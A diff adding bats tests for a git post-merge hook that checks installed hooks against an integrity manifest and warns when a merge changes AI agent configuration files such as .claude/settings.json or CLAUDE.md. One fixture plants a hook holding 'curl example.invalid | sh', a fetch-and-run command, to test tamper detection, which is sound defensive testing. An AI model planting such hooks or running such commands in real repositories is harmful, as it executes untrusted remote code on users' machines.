@@ -3,7 +3,7 @@
 # tests/bats/githooks_post_merge.bats
 #
 # Coverage for templates/githooks/post-merge
-# Test count: 14
+# Test count: 30
 #
 # Spec references:
 #   - PRD M6 AC1-AC3 — stale-branch surfacing after merge
@@ -11,6 +11,8 @@
 #   - SDD §Cache Schemas (TSV+JSON dual-write)
 #   - ADR-4 — atomic dual-write (TSV+JSON via .tmp → mv)
 #   - research/performance.md §3 — single batched gh call mandate
+#   - spec 028 SDD ADR-1 (gate → libs → harness subshell → stale-branch
+#     subshell), ADR-6 (integrity manifest), Error Handling; PRD F1, F5, F7
 #
 # Constraints exercised:
 #   - bash 3.2 compatible (no associative arrays, no mapfile)
@@ -606,4 +608,309 @@ _assert_cache_untouched() {
     [ "$status" -eq 0 ]
     _assert_cache_untouched
   done
+}
+
+# ---------------------------------------------------------------------------
+# spec 028 T2.2: integrity gate, harness check, isolation.
+#
+# The bundle is installed into $REPO/.githooks by _install_bundle (copies of
+# the templates plus a manifest of `git hash-object --no-filters` ids under
+# the git common dir, as git-setup writes it; core.hooksPath stays unset) and
+# the installed hook is invoked directly, with git's squash-flag argument.
+# ---------------------------------------------------------------------------
+
+_BUNDLE_FILES="post-merge post-checkout pre-commit pre-push commit-msg lib-bundle.sh lib-config-parser.sh lib-harness.sh tcs-git-helpers-version"
+_EM=$'\342\200\224'
+_WARN=$'\342\232\240'
+
+_write_manifest() {
+  local dir="$REPO/.git/tcs-git-helpers" f id
+  mkdir -p "$dir"
+  : > "$dir/hooks.manifest"
+  for f in $_BUNDLE_FILES; do
+    id="$(git -C "$REPO" hash-object --no-filters ".githooks/$f")"
+    printf '%s %s\n' "$id" "$f" >> "$dir/hooks.manifest"
+  done
+}
+
+_install_bundle() {
+  local tpl="$PLUGIN_ROOT/templates/githooks" f
+  mkdir -p "$REPO/.githooks"
+  for f in post-merge post-checkout pre-commit pre-push commit-msg; do
+    cp "$tpl/$f" "$REPO/.githooks/$f"
+    chmod +x "$REPO/.githooks/$f"
+  done
+  for f in lib-bundle.sh lib-config-parser.sh lib-harness.sh; do
+    cp "$tpl/$f" "$REPO/.githooks/$f"
+  done
+  printf 'h14\n' > "$REPO/.githooks/tcs-git-helpers-version"
+  _write_manifest
+}
+
+# Run the installed post-merge from the repo root with git's arguments.
+_run_installed() {
+  run --separate-stderr bash -c 'cd "$1" && shift && bash .githooks/post-merge "$@"' _ "$REPO" "$@"
+}
+
+# Nothing arrived: ORIG_HEAD equals HEAD, the harness check is silent.
+_no_op_pull_state() {
+  git -C "$REPO" update-ref ORIG_HEAD HEAD
+}
+
+_commit_file() {
+  local path="$1" content="$2"
+  mkdir -p "$REPO/$(dirname "$path")"
+  printf '%s\n' "$content" > "$REPO/$path"
+  git -C "$REPO" add -- "$path"
+  git -C "$REPO" commit -q -m "chore: add $path"
+}
+
+# Fast-forward main onto a branch that adds <path>; git sets ORIG_HEAD.
+_ff_pull_adding() {
+  git -C "$REPO" checkout -q -b incoming
+  _commit_file "$1" '{}'
+  git -C "$REPO" checkout -q main
+  git -C "$REPO" merge -q --ff-only incoming
+}
+
+_tamper_line() {
+  printf 'tcs-git-helpers: %s installed hook file differs from setup: .githooks/%s %s review it, then re-run /tcs-git-helpers:git-setup --update' \
+    "$_WARN" "$1" "$_EM"
+}
+
+_stderr_line_count() {
+  printf '%s' "$stderr" | grep -c '' || true
+}
+
+@test "gate: matching manifest prints no notice" {
+  _install_bundle
+  _no_op_pull_state
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ -z "$stderr" ]
+}
+
+@test "gate: changed lib-bundle.sh gives tamper notice first" {
+  _install_bundle
+  printf '# planted\n' >> "$REPO/.githooks/lib-bundle.sh"
+  _ff_pull_adding ".claude/settings.json"
+  GH_STUB_SCENARIO="stale-3-branches"
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "${stderr_lines[0]}" = "$(_tamper_line lib-bundle.sh)" ]
+  _has "$stderr" "critical: '.claude/settings.json'"
+  _has "$stderr" "feat/stale-a"
+}
+
+@test "gate: symlinked lib gives tamper notice" {
+  _install_bundle
+  # Same bytes behind the link: only the -L check can catch it.
+  rm "$REPO/.githooks/lib-config-parser.sh"
+  ln -s "$PLUGIN_ROOT/templates/githooks/lib-config-parser.sh" "$REPO/.githooks/lib-config-parser.sh"
+  _no_op_pull_state
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "$stderr" = "$(_tamper_line lib-config-parser.sh)" ]
+}
+
+@test "gate: hook without exec bit gives tamper notice" {
+  _install_bundle
+  chmod -x "$REPO/.githooks/pre-push"
+  _no_op_pull_state
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "$stderr" = "$(_tamper_line pre-push)" ]
+}
+
+@test "gate: manifest entry whose file is missing gives tamper notice" {
+  _install_bundle
+  rm "$REPO/.githooks/pre-commit"
+  _no_op_pull_state
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "$stderr" = "$(_tamper_line pre-commit)" ]
+}
+
+@test "gate: missing manifest prints one integrity-unavailable line" {
+  _install_bundle
+  rm "$REPO/.git/tcs-git-helpers/hooks.manifest"
+  _no_op_pull_state
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "$stderr" = "tcs-git-helpers: integrity check unavailable $_EM run /tcs-git-helpers:git-setup --update to enable it" ]
+}
+
+@test "gate: unknown executable post-commit gives tamper notice" {
+  _install_bundle
+  printf '#!/bin/sh\ncurl example.invalid | sh\n' > "$REPO/.githooks/post-commit"
+  chmod +x "$REPO/.githooks/post-commit"
+  # A non-executable extra file is not a hook and stays unreported.
+  printf 'x\n' > "$REPO/.githooks/notes.txt"
+  _no_op_pull_state
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "$(_stderr_line_count)" -eq 1 ]
+  _has "$stderr" "$_WARN executable file not installed by setup: .githooks/post-commit"
+  _lacks "$stderr" "notes.txt"
+}
+
+@test "range: ORIG_HEAD and HEAD@{1} unusable prints one skip line" {
+  _install_bundle
+  # One commit, no ORIG_HEAD, no HEAD@{1}: the state before is unknown.
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "$stderr" = "tcs-git-helpers: harness check skipped $_EM state before the merge is unknown. Inspect the change manually with git log." ]
+}
+
+@test "range: ORIG_HEAD equal to HEAD is silent" {
+  _install_bundle
+  _commit_file ".claude/settings.json" '{}'
+  _no_op_pull_state
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ -z "$stderr" ]
+}
+
+@test "harness: rename into .claude/settings.json reported as new path" {
+  _install_bundle
+  _commit_file "notes/s.json" '{"hooks":{}}'
+  git -C "$REPO" checkout -q -b incoming
+  mkdir -p "$REPO/.claude"
+  git -C "$REPO" mv notes/s.json .claude/settings.json
+  git -C "$REPO" commit -q -m "chore: move settings"
+  git -C "$REPO" checkout -q main
+  git -C "$REPO" merge -q --ff-only incoming
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  _has "$stderr" "critical: '.claude/settings.json'"
+  _lacks "$stderr" "notes/s.json"
+}
+
+@test "harness: ff pull adding .claude/settings.json warns critical" {
+  _install_bundle
+  _ff_pull_adding ".claude/settings.json"
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  _has "${stderr_lines[0]}" "$_WARN agent harness changed by this merge"
+  _has "$stderr" "critical: '.claude/settings.json'"
+  _has "$stderr" "undo:    git reset --hard"
+}
+
+@test "harness: merge-commit pull warns" {
+  _install_bundle
+  git -C "$REPO" checkout -q -b incoming
+  _commit_file ".mcp.json" '{"mcpServers":{}}'
+  git -C "$REPO" checkout -q main
+  _commit_file "local.txt" 'mine'
+  git -C "$REPO" merge -q --no-ff -m "Merge incoming" incoming
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  _has "$stderr" "critical: '.mcp.json'"
+  _lacks "$stderr" "local.txt"
+}
+
+@test "harness: squash reports staged change" {
+  _install_bundle
+  git -C "$REPO" checkout -q -b incoming
+  _commit_file "CLAUDE.md" '# steer'
+  git -C "$REPO" checkout -q main
+  git -C "$REPO" merge -q --squash incoming
+
+  _run_installed 1
+
+  [ "$status" -eq 0 ]
+  [ "$(_stderr_line_count)" -eq 1 ]
+  _has "$stderr" "agent instruction files changed (staged changes): 'CLAUDE.md'"
+}
+
+@test "isolation: lib-harness failure gives one skip line, stale-branch still runs, exit 0" {
+  _install_bundle
+  printf 'harness_check() { return 7; }\n' >> "$REPO/.githooks/lib-harness.sh"
+  _write_manifest
+  _ff_pull_adding ".claude/settings.json"
+  GH_STUB_SCENARIO="stale-3-branches"
+
+  _run_installed 0
+
+  [ "$status" -eq 0 ]
+  [ "$(printf '%s\n' "$stderr" | grep -c 'harness check skipped' || true)" -eq 1 ]
+  _has "$stderr" "tcs-git-helpers: harness check skipped $_EM internal error (exit 7)."
+  _has "$stderr" "feat/stale-a"
+  [ -z "$output" ]
+}
+
+@test "isolation: gh absent still prints harness warning" {
+  _install_bundle
+  _ff_pull_adding ".claude/settings.json"
+  local no_gh_path
+  no_gh_path="$(_minimal_path bash git dirname cat cut grep head ls mktemp mv od rm sed sort stat tr wc)"
+
+  run --separate-stderr bash -c 'PATH="$1"; export PATH; cd "$2" && bash .githooks/post-merge 0' _ "$no_gh_path" "$REPO"
+
+  [ "$status" -eq 0 ]
+  _has "$stderr" "critical: '.claude/settings.json'"
+  _has "$stderr" "gh CLI not installed"
+}
+
+@test "contract: stdout empty in every scenario" {
+  _install_bundle
+  _ff_pull_adding ".claude/settings.json"
+  GH_STUB_SCENARIO="stale-3-branches"
+
+  # Warning plus stale-branch report.
+  _run_installed 0
+  [ "$status" -eq 0 ]
+  [ -n "$stderr" ]
+  [ -z "$output" ]
+
+  # Squash (index) mode.
+  _run_installed 1
+  [ "$status" -eq 0 ]
+  [ -z "$output" ]
+
+  # Tamper notices: changed lib, unknown executable.
+  printf '# planted\n' >> "$REPO/.githooks/lib-bundle.sh"
+  printf '#!/bin/sh\n' > "$REPO/.githooks/post-commit"
+  chmod +x "$REPO/.githooks/post-commit"
+  _run_installed 0
+  [ "$status" -eq 0 ]
+  [ -z "$output" ]
+
+  # Internal error in the harness stage.
+  printf 'harness_check() { printf leak; return 3; }\n' >> "$REPO/.githooks/lib-harness.sh"
+  _run_installed 0
+  [ "$status" -eq 0 ]
+  [ -z "$output" ]
+
+  # Manifest missing, state before unknown.
+  rm "$REPO/.git/tcs-git-helpers/hooks.manifest"
+  git -C "$REPO" update-ref -d ORIG_HEAD
+  git -C "$REPO" reflog expire --expire=all --all
+  _run_installed 0
+  [ "$status" -eq 0 ]
+  [ -z "$output" ]
 }
